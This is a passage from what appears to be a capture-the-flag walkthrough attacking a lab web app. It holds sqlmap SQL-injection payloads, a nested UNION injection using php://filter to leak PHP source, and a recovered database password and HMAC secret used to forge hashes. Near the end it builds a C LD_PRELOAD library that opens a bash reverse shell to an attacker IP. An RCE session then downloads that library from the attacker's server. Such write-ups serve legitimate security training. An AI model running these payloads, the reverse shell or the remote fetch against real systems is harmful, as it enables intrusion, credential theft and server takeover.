+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): &#x27; in &#x27;WHERE&#x27;
+[09:48:17] [INFO] retrieved: &#x27;/var/www/images/cat1.jpg&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat10.webp&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat11.webp&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat12.webp&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat13.jpg&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat14.webp&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat15.webp&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat16.webp&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat2.jpg&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat3.jpg&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat4.jpg&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat5.avif&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat6.avif&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat7.png&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat8.webp&#x27;
+[09:48:18] [INFO] retrieved: &#x27;/var/www/images/cat9.webp&#x27;
+Database: web
+Table: images
+[16 entries]
++----------------------------+
+| path                       |
++----------------------------+
+| /var/www/images/cat1.jpg   |
+| /var/www/images/cat10.webp |
+| /var/www/images/cat11.webp |
+| /var/www/images/cat12.webp |
+| /var/www/images/cat13.jpg  |
+| /var/www/images/cat14.webp |
+| /var/www/images/cat15.webp |
+| /var/www/images/cat16.webp |
+| /var/www/images/cat2.jpg   |
+| /var/www/images/cat3.jpg   |
+| /var/www/images/cat4.jpg   |
+| /var/www/images/cat5.avif  |
+| /var/www/images/cat6.avif  |
+| /var/www/images/cat7.png   |
+| /var/www/images/cat8.webp  |
+| /var/www/images/cat9.webp  |
++----------------------------+
+
+
+[09:48:19] [INFO] table &#x27;web.images&#x27; dumped to CSV file &#x27;/root/.local/share/sqlmap/output/10.64.191.227/dump/web/images.csv&#x27;                                                                                                            
+[09:48:19] [INFO] fetched data logged to text files under &#x27;/root/.local/share/sqlmap/output/10.64.191.227&#x27;
+
+
+[*] ending @ 09:48:19 /2026-11-21/</code></pre>
+<div class="callout"><strong>Note:</strong> It looks like the database doesn't contain the HMAC secret key. We only found standard album data and the paths to the images (/var/www/images/...).
+<br>
+<br>This is a crucial finding: the web server root is likely /var/www/. Because the key isn't in the database, it's almost certainly hardcoded in one of the PHP files (like a config.php or directly inside image.php).
+<br>
+<br>We have two ways to get the source code and find the key: using sqlmap to read files via the SQL injection, or manually using the UNION injection.
+<br>
+<br></div>
+<h2>Testing Local File Access</h2>
+<pre><code>root in /home/yoinkas 
+❯ sqlmap -u &quot;http://10.64.191.227/album.php?short_tag=cute&quot; -p short_tag --file-read=&quot;/var/www/html/image.php&quot;
+        ___
+       __H__
+ ___ ___[&quot;]_____ ___ ___  {1.10.10#stable}
+|_ -| . [&quot;]     | .&#x27;| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user&#x27;s responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+
+[*] starting @ 09:49:46 /2026-11-21/
+
+
+[09:49:46] [INFO] resuming back-end DBMS &#x27;mysql&#x27; 
+[09:49:46] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: short_tag (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: short_tag=cute&#x27; AND 2972=2972 AND &#x27;bzwo&#x27;=&#x27;bzwo
+
+
+    Type: error-based
+    Title: MySQL &gt;= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)
+    Payload: short_tag=cute&#x27; AND EXTRACTVALUE(6247,CONCAT(0x5c,0x717a6a7a71,(SELECT (ELT(6247=6247,1))),0x71706b7071)) AND &#x27;SnSF&#x27;=&#x27;SnSF
+
+
+    Type: time-based blind
+    Title: MySQL &gt;= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: short_tag=cute&#x27; AND (SELECT 6824 FROM (SELECT(!SLEEP(5)))qrNS) AND &#x27;iKHo&#x27;=&#x27;iKHo
+
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 1 column
+    Payload: short_tag=-4090&#x27; UNION ALL SELECT CONCAT(0x717a6a7a71,0x4a504c6374556b6a544c616241715144504e4c5a6f4a41556d4141794d5775414243707a5870686c,0x71706b7071)-- -
+---
+[09:49:46] [INFO] the back-end DBMS is MySQL
+web server operating system: Linux Debian
+web application technology: PHP 8.4.4, Apache 2.4.62
+back-end DBMS: MySQL &gt;= 5.1 (MariaDB fork)
+[09:49:46] [INFO] fingerprinting the back-end DBMS operating system
+[09:49:46] [WARNING] reflective value(s) found and filtering out
+[09:49:46] [INFO] the back-end DBMS operating system is Linux
+[09:49:46] [INFO] fetching file: &#x27;/var/www/html/image.php&#x27;
+[09:49:46] [INFO] retrieved: &#x27; &#x27;
+[09:49:46] [ERROR] no data retrieved
+[09:49:46] [INFO] fetched data logged to text files under &#x27;/root/.local/share/sqlmap/output/10.64.191.227&#x27;
+
+
+[*] ending @ 09:49:46 /2026-11-21/
+
+
+                                                                                                                    
+
+
+root in /home/yoinkas</code></pre>
+<div class="callout"><strong>Note:</strong> The --file-read command failed because the database user likely doesn't have the FILE privilege, or secure_file_priv is enabled (which restricts LOAD_FILE()). This is very common.
+<br>
+<br>However, we know the web root is likely /var/www/ or /var/www/html/ because the images are stored in /var/www/images/. Let's pivot and try a few different approaches to get the source code or find the secret key.</div>
+<p>We may also have a WAF put into place because all of my Sqlmap commands are showing errors&nbsp;</p>
+<h2>Web Root and File Discovery</h2>
+<pre><code>root in /home/yoinkas 
+❯       feroxbuster --url &quot;http://10.64.191.227&quot; --wordlist /usr/share/wordlists/seclists.bak/Discovery/Web-Content/raft-large-directories.txt --threads 100 --extensions &quot;php,txt&quot; --random-agent
+
+
+                                                                                                                    
+ ___  ___  __   __     __      __         __   ___
+|__  |__  |__) |__) | /  `    /  \ \_/ | |  \ |__
+|    |___ |  \ |  \ | \__,    \__/ / \ | |__/ |___
+by Ben &quot;epi&quot; Risher 🤓                 ver: 2.13.1
+───────────────────────────┬──────────────────────
+ 🎯  Target Url            │ http://10.64.191.227/
+ 🚩  In-Scope Url          │ 10.64.191.227
+ 🚀  Threads               │ 100
+ 📖  Wordlist              │ /usr/share/wordlists/seclists.bak/Discovery/Web-Content/raft-large-directories.txt
+ 👌  Status Codes          │ All Status Codes!
+ 💥  Timeout (secs)        │ 7
+ 🦡  User-Agent            │ Random
+ 💉  Config File           │ /etc/feroxbuster/ferox-config.toml
+ 🔎  Extract Links         │ true
+ 💲  Extensions            │ [php, txt]
+ 🏁  HTTP methods          │ [GET]
+ 🔃  Recursion Depth       │ 4
+ 🎉  New Version Available │ https://github.com/epi052/feroxbuster/releases/latest
+───────────────────────────┴──────────────────────
+ 🏁  Press [ENTER] to use the Scan Management Menu™
+──────────────────────────────────────────────────
+404      GET        9l       31w      275c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter
+403      GET        9l       28w      278c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter
+200      GET       87l      421w     2830c http://10.64.191.227/style.css
+200      GET        5l       29w      233c http://10.64.191.227/image.php
+200      GET       24l       63w      898c http://10.64.191.227/index.php
+200      GET       18l      106w      841c http://10.64.191.227/album.php
+200      GET       24l       63w      898c http://10.64.191.227/
+200      GET        0l        0w        0c http://10.64.191.227/dbconfig.php
+[####################] - 61s   186855/186855  0s      found:6       errors:0      
+[####################] - 60s   186849/186849  3100/s  http://10.64.191.227/</code></pre>
+<p>we can see we have a dbconfig.php but we cant open it because its php and the browser cant execute php.</p>
+<pre><code>http://10.64.191.227/album.php?short_tag=cute&#x27; UNION SELECT LOAD_FILE(0x2f7661722f7777772f68746d6c2f6462636f6e6669672e706870)-- -</code></pre>
+<figure><img src="assets/image-06.png" alt="Pasted 11/21/2026, 10:06:43 AM"><figcaption>Pasted 11/21/2026, 10:06:43 AM</figcaption></figure>
+<p><span class="important-text">view-source:http://10.64.191.227/album.php?short_tag=;</span></p>
+<p>if we put a ; then we will get a hacking attempt&nbsp;</p>
+<figure><img src="assets/image-07.png" alt="Pasted 11/21/2026, 10:39:22 AM"><figcaption>Pasted 11/21/2026, 10:39:22 AM</figcaption></figure>
+<h2>Investigating the Input Filter</h2>
+<pre><code>ffuf -u &#x27;http://10.10.152.169/album.php?short_tag=FUZZ&#x27; -w /usr/share/seclists/Fuzzing/special-chars.txt -mr &#x27;Hacking attempt&#x27;</code></pre>
+<pre><code>root in THM/MAChines/Moebius via 🐍 v3.14.10 
+❯ ffuf -u &#x27;http://10.64.191.227/album.php?short_tag=FUZZ&#x27; -w /usr/share/wordlists/seclists.bak/Fuzzing/special-chars.txt -mr &#x27;Hacking attempt&#x27; 
+
+
+        /&#x27;___\  /&#x27;___\           /&#x27;___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+
+       v2.3.0
+________________________________________________
+
+
+ :: Method           : GET
+ :: URL              : http://10.64.191.227/album.php?short_tag=FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/seclists.bak/Fuzzing/special-chars.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Regexp: Hacking attempt
+________________________________________________
+
+
+;                       [Status: 200, Size: 268, Words: 18, Lines: 11, Duration: 1150ms]
+/                       [Status: 200, Size: 268, Words: 18, Lines: 11, Duration: 3183ms]
+:: Progress: [32/32] :: Job [1/1] :: 7 req/sec :: Duration: [0:00:04] :: Errors: 0 ::</code></pre>
+<pre><code>root in THM/MAChines/Moebius via 🐍 v3.14.10 took 4s 
+❯ sqlmap -u &#x27;http://10.64.191.227/album.php?short_tag=smart&#x27; -p short_tag --risk 3 --level 5 --batch -D web --statement --hex
+        ___
+       __H__
+ ___ ___[&quot;]_____ ___ ___  {1.10.10#stable}
+|_ -| . [.]     | .&#x27;| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user&#x27;s responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+
+[*] starting @ 10:44:14 /2026-11-21/
+
+
+[10:44:14] [INFO] resuming back-end DBMS &#x27;mysql&#x27; 
+[10:44:14] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: short_tag (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: short_tag=cute&#x27; AND 2972=2972 AND &#x27;bzwo&#x27;=&#x27;bzwo
+
+
+    Type: error-based
+    Title: MySQL &gt;= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)
+    Payload: short_tag=cute&#x27; AND EXTRACTVALUE(6247,CONCAT(0x5c,0x717a6a7a71,(SELECT (ELT(6247=6247,1))),0x71706b7071)) AND &#x27;SnSF&#x27;=&#x27;SnSF
+
+
+    Type: time-based blind
+    Title: MySQL &gt;= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: short_tag=cute&#x27; AND (SELECT 6824 FROM (SELECT(!SLEEP(5)))qrNS) AND &#x27;iKHo&#x27;=&#x27;iKHo
+
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 1 column
+    Payload: short_tag=-4090&#x27; UNION ALL SELECT CONCAT(0x717a6a7a71,0x4a504c6374556b6a544c616241715144504e4c5a6f4a41556d4141794d5775414243707a5870686c,0x71706b7071)-- -
+---
+[10:44:14] [INFO] the back-end DBMS is MySQL
+web server operating system: Linux Debian
+web application technology: PHP 8.4.4, Apache 2.4.62
+back-end DBMS: MySQL &gt;= 5.1 (MariaDB fork)
+[10:44:14] [INFO] fetching SQL statements
+[10:44:15] [WARNING] reflective value(s) found and filtering out
+[10:44:15] [WARNING] possible server trimmed output detected (probably due to its length and/or content): 53454C4543542069642066726F6D20616C62756D732077686572652073686F72745F746167203D20272D373437362720554E494F4E20414C4C2053454C45435420434F4E434154283078373137613661376137312C4845582849464E554&#x27; in &#x27;WHERE&#x27;
+[10:44:16] [INFO] retrieved: &#x27;SELECT id from albums where short_tag = &#x27;smart&#x27; AND EXTRACTVALUE(1189,CONCAT(0x5c,0...
+SQL statements [1]:
+[*] SELECT id from albums where short_tag = &#x27;smart&#x27; AND EXTRACTVALUE(1189,CONCAT(0x5c,0x717a6a7a71,(SELECT MID((HEX(IFNULL(CAST(INFO AS CHAR CHARACTER SET utf8mb4),0x20))),325,18) FROM INFORMATION_SCHEMA.PROCESSLIST),0x71706b7071)) AND &#x27;QjdA&#x27;=&#x27;Wjdu&#x27;
+
+
+[10:44:16] [INFO] fetched data logged to text files under &#x27;/root/.local/share/sqlmap/output/10.64.191.227&#x27;
+
+
+[*] ending @ 10:44:16 /2026-11-21/</code></pre>
+<pre><code>http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%200--%20-</code></pre>
+<pre><code>&lt;!<span class="tok-const">DOCTYPE</span> html&gt;
+&lt;html lang="en"&gt;
+&lt;head&gt;
+&lt;meta charset="UTF-8"&gt;
+&lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;
+&lt;title&gt;Image Grid&lt;/title&gt;
+&lt;link rel="stylesheet" href="/style.css"&gt; &lt;!-- Link to external <span class="tok-const">CSS</span> file --&gt;
+&lt;/head&gt;
+&lt;body&gt;
+
+
+<span class="important-text">&lt;!-- Short tag: jxf' <span class="tok-const">UNION</span> <span class="tok-const">SELECT</span> 0-- - - Album <span class="tok-const">ID</span>: 0--&gt;
+</span>&lt;div class="grid-container"&gt;
+&lt;/div&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<pre><code>http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%20%220%20UNION%20SELECT%20111%2C222%2C333--%20-%22--%20-</code></pre>
+<figure><img src="assets/image-08.png" alt="Pasted 11/21/2026, 10:58:40 AM"><figcaption>Pasted 11/21/2026, 10:58:40 AM</figcaption></figure>
+<figure><img src="assets/image-09.png" alt="Pasted 11/21/2026, 10:59:48 AM"><figcaption>Pasted 11/21/2026, 10:59:48 AM</figcaption></figure>
+<pre><code>http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%20%220%20UNION%20SELECT%201%2C2%2C0x2f6574632f706173737764--%20-%22--%20-</code></pre>
+<figure><img src="assets/image-10.png" alt="Pasted 11/21/2026, 11:04:11 AM"><figcaption>Pasted 11/21/2026, 11:04:11 AM</figcaption></figure>
+<p><span class="important-text">http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%20%220%20UNION%20SELECT%201%2C2%2C0x7068703a2f2f66696c7465722f636f6e766572742e6261736536342d656e636f64652f7265736f757263653d2f7661722f7777772f68746d6c2f616c62756d2e706870--%20-%22--%20-</span></p>
+<h2>Recovering Application Source</h2>
+<pre><code>root in /home/yoinkas/Downloads via 🐘 v8.4.27 via 🐍 v3.14.10 
+❯ echo &#x27;PCFET0NUWVBFIGh0bWw+CjxodG1sIGxhbmc9ImVuIj4KPGhlYWQ+CjxtZXRhIGNoYXJzZXQ9IlVURi04Ij4KPG1ldGEgbmFtZT0idmlld3BvcnQiIGNvbnRlbnQ9IndpZHRoPWRldmljZS13aWR0aCwgaW5pdGlhbC1zY2FsZT0xLjAiPgo8dGl0bGU+SW1hZ2UgR3JpZDwvdGl0bGU+CjxsaW5rIHJlbD0ic3R5bGVzaGVldCIgaHJlZj0iL3N0eWxlLmNzcyI+IDwhLS0gTGluayB0byBleHRlcm5hbCBDU1MgZmlsZSAtLT4KPC9oZWFkPgo8Ym9keT4KCjw/cGhwCgppbmNsdWRlKCdkYmNvbmZpZy5waHAnKTsKCnRyeSB7CiAgICAvLyBDcmVhdGUgYSBuZXcgUERPIGluc3RhbmNlCiAgICAkY29ubiA9IG5ldyBQRE8oIm15c3FsOmhvc3Q9JHNlcnZlcm5hbWU7ZGJuYW1lPSRkYm5hbWUiLCAkdXNlcm5hbWUsICRwYXNzd29yZCk7CiAgICAKICAgIC8vIFNldCBQRE8gZXJyb3IgbW9kZSB0byBleGNlcHRpb24KICAgICRjb25uLT5zZXRBdHRyaWJ1dGUoUERPOjpBVFRSX0VSUk1PREUsIFBETzo6RVJSTU9ERV9FWENFUFRJT04pOwogICAgCiAgICBpZiAocHJlZ19tYXRjaCgnL1tcLztdLycsICRfR0VUWydzaG9ydF90YWcnXSkpIHsKICAgICAgICAvLyBJZiBpdCBkb2VzLCB0ZXJtaW5hdGUgd2l0aCBhbiBlcnJvciBtZXNzYWdlCiAgICAgICAgZGllKCJIYWNraW5nIGF0dGVtcHQiKTsKICAgIH0KCiAgICAkYWxidW1faWQgPSAiU0VMRUNUIGlkIGZyb20gYWxidW1zIHdoZXJlIHNob3J0X3RhZyA9ICciIC4gJF9HRVRbJ3Nob3J0X3RhZyddIC4gIiciOwogICAgJHJlc3VsdF9hbGJ1bSA9ICRjb25uLT5wcmVwYXJlKCRhbGJ1bV9pZCk7CiAgICAkcmVzdWx0X2FsYnVtLT5leGVjdXRlKCk7CiAgICAgCiAgICAkcj0kcmVzdWx0X2FsYnVtLT5mZXRjaCgpOwogICAgJGlkPSRyWydpZCddOwogICAgCiAgICAgCiAgICAvLyBGZXRjaCBpbWFnZSBJRHMgZnJvbSB0aGUgZGF0YWJhc2UKICAgICRzcWxfaWRzID0gIlNFTEVDVCAqIEZST00gaW1hZ2VzIHdoZXJlIGFsYnVtX2lkPSIgLiAkaWQ7CiAgICAkc3RtdF9wYXRoPSAkY29ubi0+cHJlcGFyZSgkc3FsX2lkcyk7CiAgICAkc3RtdF9wYXRoLT5leGVjdXRlKCk7CiAgICAKICAgIC8vIERpc3BsYXkgdGhlIGFsYnVtIGlkCiAgICBlY2hvICI8IS0tIFNob3J0IHRhZzogIiAuICRfR0VUWydzaG9ydF90YWcnXSAuICIgLSBBbGJ1bSBJRDogIiAuICRpZCAuICItLT5cbiI7CiAgICAvLyBEaXNwbGF5IGltYWdlcyBpbiBhIGdyaWQKICAgIGVjaG8gJzxkaXYgY2xhc3M9ImdyaWQtY29udGFpbmVyIj4nIC4gIlxuIjsKICAgIGZvcmVhY2ggKCRzdG10X3BhdGggYXMgJHJvdykgewogICAgICAgIC8vIEdldCB0aGUgaW1hZ2UgSUQKICAgICAgICAkcGF0aCA9ICRyb3dbInBhdGgiXTsKICAgICAgICAkaGFzaCA9IGhhc2hfaG1hYygnc2hhMjU2JywgJHBhdGgsICRTRUNSRVRfS0VZKTsKCiAgICAgICAgLy8gQ3JlYXRlIGxpbmsgdG8gaW1hZ2UucGhwIHdpdGggaW1hZ2UgSUQKICAgICAgICBlY2hvICc8ZGl2IGNsYXNzPSJpbWFnZS1jb250YWluZXIiPicgLiAiXG4iOwogICAgICAgIGVjaG8gJzxhIGhyZWY9Ii9pbWFnZS5waHA/aGFzaD0nLiAkaGFzaCAuICcmcGF0aD0nIC4gJHBhdGggLiAnIj4nOwogICAgICAgIGVjaG8gJzxpbWcgc3JjPSIvaW1hZ2UucGhwP2hhc2g9Jy4gJGhhc2ggLiAnJnBhdGg9JyAuICRwYXRoIC4gJyIgYWx0PSJJbWFnZSBwYXRoOiAnIC4gJHBhdGggLiAnIj4nOwogICAgICAgIGVjaG8gIjwvYT5cbiI7CiAgICAgICAgZWNobyAiPC9kaXY+XG4iOzsKICAgIH0KICAgIGVjaG8gIjwvZGl2PlxuIjsKfSBjYXRjaChQRE9FeGNlcHRpb24gJGUpIHsKICAgIGVjaG8gIkNvbm5lY3Rpb24gZmFpbGVkOiAiIC4gJGUtPmdldE1lc3NhZ2UoKTsKfQoKLy8gQ2xvc2UgdGhlIGNvbm5lY3Rpb24KJGNvbm4gPSBudWxsOwoKPz4KPC9ib2R5Pgo8L2h0bWw+Cg==&#x27; | base64 -d
+&lt;!DOCTYPE html&gt;
+&lt;html lang=&quot;en&quot;&gt;
+&lt;head&gt;
+&lt;meta charset=&quot;UTF-8&quot;&gt;
+&lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1.0&quot;&gt;
+&lt;title&gt;Image Grid&lt;/title&gt;
+&lt;link rel=&quot;stylesheet&quot; href=&quot;/style.css&quot;&gt; &lt;!-- Link to external CSS file --&gt;
+&lt;/head&gt;
+&lt;body&gt;
+
+
+&lt;?php
+
+
+include(&#x27;dbconfig.php&#x27;);
+
+
+try {
+    // Create a new PDO instance
+    $conn = new PDO(&quot;mysql:host=$servername;dbname=$dbname&quot;, $username, $password);
+    
+    // Set PDO error mode to exception
+    $conn-&gt;setAttribute(PDO::ATTR_ERRMODE, PDO::ERRMODE_EXCEPTION);
+    
+    if (preg_match(&#x27;/[\/;]/&#x27;, $_GET[&#x27;short_tag&#x27;])) {
+        // If it does, terminate with an error message
+        die(&quot;Hacking attempt&quot;);
+    }
+
+
+    $album_id = &quot;SELECT id from albums where short_tag = &#x27;&quot; . $_GET[&#x27;short_tag&#x27;] . &quot;&#x27;&quot;;
+    $result_album = $conn-&gt;prepare($album_id);
+    $result_album-&gt;execute();
+     
+    $r=$result_album-&gt;fetch();
+    $id=$r[&#x27;id&#x27;];
+    
+     
+    // Fetch image IDs from the database
+    $sql_ids = &quot;SELECT * FROM images where album_id=&quot; . $id;
+    $stmt_path= $conn-&gt;prepare($sql_ids);
+    $stmt_path-&gt;execute();
+    
+    // Display the album id
+    echo &quot;&lt;!-- Short tag: &quot; . $_GET[&#x27;short_tag&#x27;] . &quot; - Album ID: &quot; . $id . &quot;--&gt;\n&quot;;
+    // Display images in a grid
+    echo &#x27;&lt;div class=&quot;grid-container&quot;&gt;&#x27; . &quot;\n&quot;;
+    foreach ($stmt_path as $row) {
+        // Get the image ID
+        $path = $row[&quot;path&quot;];
+        $hash = hash_hmac(&#x27;sha256&#x27;, $path, $SECRET_KEY);
+
+
+        // Create link to image.php with image ID
+        echo &#x27;&lt;div class=&quot;image-container&quot;&gt;&#x27; . &quot;\n&quot;;
+        echo &#x27;&lt;a href=&quot;/image.php?hash=&#x27;. $hash . &#x27;&amp;path=&#x27; . $path . &#x27;&quot;&gt;&#x27;;
+        echo &#x27;&lt;img src=&quot;/image.php?hash=&#x27;. $hash . &#x27;&amp;path=&#x27; . $path . &#x27;&quot; alt=&quot;Image path: &#x27; . $path . &#x27;&quot;&gt;&#x27;;
+        echo &quot;&lt;/a&gt;\n&quot;;
+        echo &quot;&lt;/div&gt;\n&quot;;;
+    }
+    echo &quot;&lt;/div&gt;\n&quot;;
+} catch(PDOException $e) {
+    echo &quot;Connection failed: &quot; . $e-&gt;getMessage();
+}
+
+
+// Close the connection
+$conn = null;
+
+
+?&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p>NOW FOR DBCONFIG.PHP !!</p>
+<pre><code>http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%20%220%20UNION%20SELECT%201%2C2%2C0x7068703a2f2f66696c7465722f636f6e766572742e6261736536342d656e636f64652f7265736f757263653d2f7661722f7777772f68746d6c2f6462636f6e6669672e706870--%20-%22--%20-</code></pre>
+<pre><code>root in /home/yoinkas/Downloads via 🐘 v8.4.27 via 🐍 v3.14.10 
+❯ cat image\(3\).php 
+PD9waHAKLy8gRGF0YWJhc2UgY29ubmVjdGlvbiBzZXR0aW5ncwokc2VydmVybmFtZSA9ICJkYiI7CiR1c2VybmFtZSA9ICJ3ZWIiOwokcGFzc3dvcmQgPSAiVEFKbkY2WXVJb3Q4M1gzZyI7CiRkYm5hbWUgPSAid2ViIjsKCgokU0VDUkVUX0tFWT0nYW44aDZvVGxOQjlOMEhOY0pNUFlKV3lwUFIyNzg2SVE0STN3b1BBMUJxb0o3aHpJUzBxUVdpMkVLbUp2QWdPVyc7Cj8+                                                                                                                                                                                                                                            
+
+
+root in /home/yoinkas/Downloads via 🐘 v8.4.27 via 🐍 v3.14.10 
+❯ echo &#x27;PD9waHAKLy8gRGF0YWJhc2UgY29ubmVjdGlvbiBzZXR0aW5ncwokc2VydmVybmFtZSA9ICJkYiI7CiR1c2VybmFtZSA9ICJ3ZWIiOwokcGFzc3dvcmQgPSAiVEFKbkY2WXVJb3Q4M1gzZyI7CiRkYm5hbWUgPSAid2ViIjsKCgokU0VDUkVUX0tFWT0nYW44aDZvVGxOQjlOMEhOY0pNUFlKV3lwUFIyNzg2SVE0STN3b1BBMUJxb0o3aHpJUzBxUVdpMkVLbUp2QWdPVyc7Cj8+&#x27; | base64 -d                                                                                                                                                                                                                               
+&lt;?php
+// Database connection settings
+$servername = &quot;db&quot;;
+$username = &quot;web&quot;;
+$password = &quot;TAJnF6YuIot83X3g&quot;;
+$dbname = &quot;web&quot;;
+
+
+
+
+$SECRET_KEY=&#x27;an8h6oTlNB9N0HNcJMPYJWypPR2786IQ4I3woPA1BqoJ7hzIS0qQWi2EKmJvAgOW&#x27;;
+?&gt;</code></pre>
+<pre><code>root in /home/yoinkas/Downloads via 🐘 v8.4.27 via 🐍 v3.14.10 
+❯ php -r &quot;echo hash_hmac(&#x27;sha256&#x27;, &#x27;/etc/passwd&#x27;, &#x27;an8h6oTlNB9N0HNcJMPYJWypPR2786IQ4I3woPA1BqoJ7hzIS0qQWi2EKmJvAgOW&#x27;) . PHP_EOL;&quot;
+9fa6eacac1714e10527da6f9cf8570e46a5747d9ace37f4f9e963f990429310d</code></pre>
+<h2>PHP Filter Chain Remote Code Execution</h2>
+<pre><code>root in /home/yoinkas/Downloads via C v16.2.0-gcc via 🐍 v3.14.10 took 28s 
+❯ cat shell.c  
+#include &lt;stdio.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;stdlib.h&gt;
+
+
+void _init() {
+    unsetenv(&quot;LD_PRELOAD&quot;);
+    // Change 10.10.14.5 to your Kali Linux IP (tun0), and 443 to your preferred port
+    system(&quot;bash -c &#x27;bash -i &gt;&amp; /dev/tcp/192.168.137.45/443 0&gt;&amp;1&#x27;&quot;);
+}
+                                                                                                                                                                                                                                            
+
+
+root in /home/yoinkas/Downloads via C v16.2.0-gcc via 🐍 v3.14.10 
+❯ gcc -fPIC -shared -o shell.so shell.c -nostartfiles</code></pre>
+<pre><code>root in php_filter_chain_generator on  main [?] via 🐍 v3.14.10 took 4m33s 
+❯ python3 rce.py
+[*] Target: http://10.64.191.227/image.php
+[*] Hash: cac0be34f36cdc4698f2ab3c480782ed1d76840dcef0ed6c7b35ac286010bf68
+[*] Interactive RCE Session Started. Type &#x27;exit&#x27; to quit.
+
+
+php&gt; file_put_contents(&quot;/tmp/shell.so&quot;, file_get_contents(&quot;http://192.168.137.45:8000/shell.so&quot;));
+&lt;br /&gt;
